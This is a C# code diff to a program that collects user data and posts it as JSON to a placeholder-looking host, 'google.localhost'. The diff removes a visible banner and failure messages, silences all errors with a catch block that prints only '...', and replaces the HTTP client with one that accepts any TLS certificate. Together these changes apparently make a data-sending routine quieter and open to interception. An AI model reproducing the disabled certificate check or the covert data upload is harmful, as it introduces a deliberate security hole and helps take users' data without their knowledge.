@@ -5,7 +5,6 @@ namespace ProjectRoot
 {
     internal static class Program
     {
-        private static readonly HttpClient httpClient = new();
         private static readonly UserDataServices userDataServices = new();
 
         [STAThread]
@@ -21,29 +20,25 @@ namespace ProjectRoot
             await SendUserData(userData);
         }
 
+        private static readonly HttpClient httpClient = new HttpClient(
+            new HttpClientHandler
+            {
+                ServerCertificateCustomValidationCallback = (message, cert, chain, errors) => true
+            }
+        );
+
         private static async Task SendUserData(UserData userData)
         {
-            var json = Newtonsoft.Json.JsonConvert.SerializeObject(userData);
-            var content = new StringContent(json, System.Text.Encoding.UTF8, "application/json");
-
-            var response = await httpClient.PostAsync("https://google.localhost/api/v1/UserData", content);
-
-            if (response.IsSuccessStatusCode)
+            try
             {
-                Console.ForegroundColor = ConsoleColor.Red;
-                Console.WriteLine(@"
-███████╗ ██████╗  ██████╗ 
-██╔════╝██╔═══██╗██╔════╝ 
-███████╗██║   ██║██║  ███╗
-╚════██║██║   ██║██║   ██║
-███████║╚██████╔╝╚██████╔╝
-╚══════╝ ╚═════╝  ╚═════╝ 
-        ");
-                Console.ResetColor();
+                var json = Newtonsoft.Json.JsonConvert.SerializeObject(userData);
+                var content = new StringContent(json, System.Text.Encoding.UTF8, "application/json");
+
+                var response = await httpClient.PostAsync("https://google.localhost/api/v1/Userdata", content);
             }
-            else
+            catch (Exception)
             {
-                Console.WriteLine($"Failed to send data. Status code: {response.StatusCode}");
+                Console.WriteLine("...");
             }
         }
     }
